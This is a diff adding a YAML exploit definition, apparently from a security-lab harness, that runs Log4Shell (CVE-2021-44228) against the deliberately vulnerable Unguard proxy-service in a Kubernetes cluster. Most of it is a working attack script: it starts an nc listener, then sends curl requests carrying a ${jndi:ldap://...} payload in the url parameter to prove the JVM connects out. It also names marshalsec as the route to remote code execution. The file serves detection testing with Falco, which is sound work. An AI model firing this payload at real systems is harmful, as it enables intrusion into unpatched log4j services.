@@ -1,0 +1,88 @@
+id: unguard-log4shell
+name: Unguard Log4Shell (CVE-2021-44228)
+desc: |
+  Log4Shell (CVE-2021-44228) in the Unguard proxy-service. Its GET / endpoint
+  logs the user-controlled `url` param with vulnerable log4j-core 2.4
+  (ProxyController.logger.info(url)), so a url of ${jndi:ldap://<attacker>/x}
+  makes the JVM resolve the JNDI reference and open an outbound LDAP connection
+  to the attacker.
+
+  To stay in-cluster (local-only), the exploit pod runs its own nc LDAP
+  listener and points the payload at its own pod IP; catching the connection
+  proves the injection fired. Full RCE would swap nc for a marshalsec LDAP
+  referral serving a malicious class - deliberately out of scope. The same
+  payload also works via the UI "Share URL" field.
+
+  Falco: proxy-service makes an unexpected outbound connection to the attacker
+  pod (egress-anomaly rule).
+
+  If the exploit pod is stuck Pending on image pull, preload the image once:
+  kind load docker-image curlimages/curl:8.11.1 --name cloud-computing
+image: curlimages/curl:8.11.1
+env:
+  - name: PROXY_SERVICE_ADDRESS
+    value: http://unguard-proxy-service.unguard.svc.cluster.local
+    desc: proxy-service URL (FQDN, since the exploit pod runs in another namespace). The vulnerable GET / endpoint is at the service root.
+  - name: JNDI_PORT
+    value: "1389"
+    desc: Port the exploit pod listens on and that the payload points at. Must be > 1024 (the curl image runs as non-root).
+  - name: LOOKUP_MARKER
+    value: log4shell-unguard
+    desc: Path component of the JNDI URL. Informational only - the listener does not answer the bind, so it never reaches the callback; the outbound connection itself is the proof.
+  - name: LISTEN_SECONDS
+    value: "25"
+    desc: Seconds the callback listener waits for the proxy-service JVM to connect back.
+tags:
+  - log4shell
+  - cve-2021-44228
+  - rce
+  - unguard
+  - kubernetes
+links:
+  - https://github.com/dynatrace-oss/unguard
+  - https://nvd.nist.gov/vuln/detail/CVE-2021-44228
+  - https://logging.apache.org/log4j/2.x/security.html
+steps:
+  log4shell_callback:
+    name: Trigger the JNDI lookup and catch the LDAP callback
+    desc: |
+      Starts an in-pod LDAP listener (busybox nc) on the exploit pod's own IP,
+      then sends the ${jndi:ldap://<pod-ip>:$JNDI_PORT/...} payload in the `url`
+      param to proxy-service GET /. The JVM evaluates it and connects back; the
+      listener captures the LDAP bindRequest - direct proof of the outbound
+      reach-out. Sent a few times because the first JNDI lookup can race with
+      class-loading/DNS; stops as soon as a callback lands. The proxy-service's
+      own HTTP fetch of the (non-URL) payload failing afterwards is expected.
+    commands:
+      - echo "[*] Log4Shell (CVE-2021-44228) against the Unguard proxy-service GET / (logger.info(url) on log4j-core 2.4)"
+      - |
+        POD_IP=$(hostname -i | awk '{print $1}')
+        echo "[*] Exploit pod IP (in-cluster LDAP callback listener): $POD_IP:$JNDI_PORT"
+        rm -f /tmp/ldap.log
+        ( timeout "$LISTEN_SECONDS" nc -l -p "$JNDI_PORT" > /tmp/ldap.log 2>&1 ) &
+        NCPID=$!
+        sleep 1
+        PAYLOAD='${jndi:ldap://'"$POD_IP:$JNDI_PORT"'/'"$LOOKUP_MARKER"'}'
+        echo "[*] Sending the Log4Shell payload in the url param to $PROXY_SERVICE_ADDRESS/ :"
+        echo "[*]   url=$PAYLOAD"
+        i=1
+        while [ "$i" -le 5 ]; do
+          curl -sS -o /dev/null -w "[*] attempt $i: proxy-service returned HTTP %{http_code} (its own fetch of the payload is expected to fail)\n" \
+            --get "$PROXY_SERVICE_ADDRESS/" \
+            --data-urlencode "url=$PAYLOAD" \
+            --data-urlencode "header=en" || true
+          sleep 2
+          [ -s /tmp/ldap.log ] && break
+          i=$((i + 1))
+        done
+        kill "$NCPID" 2>/dev/null
+        wait "$NCPID" 2>/dev/null || true
+        echo "=== Bytes received on the LDAP callback port ($(wc -c < /tmp/ldap.log) bytes; printable chars only) ==="
+        tr -cd '[:print:]\n' < /tmp/ldap.log | head -c 400 || true
+        echo ""
+        if [ -s /tmp/ldap.log ]; then
+          echo "[+] LOG4SHELL CONFIRMED - the proxy-service JVM opened an outbound LDAP connection to the attacker pod ($POD_IP:$JNDI_PORT)."
+          echo "[+] The captured bytes are the LDAP bindRequest - the jndi/ldap payload in the url param was evaluated by log4j (JndiLookup) on log4j-core 2.4. A full LDAP referral (e.g. marshalsec) here would escalate to remote code execution."
+        else
+          echo "[-] No callback received - the proxy-service did not reach the listener. Check the log4j version/JndiLookup, the url param, or pod-to-pod connectivity (a NetworkPolicy could block egress)."
+        fi
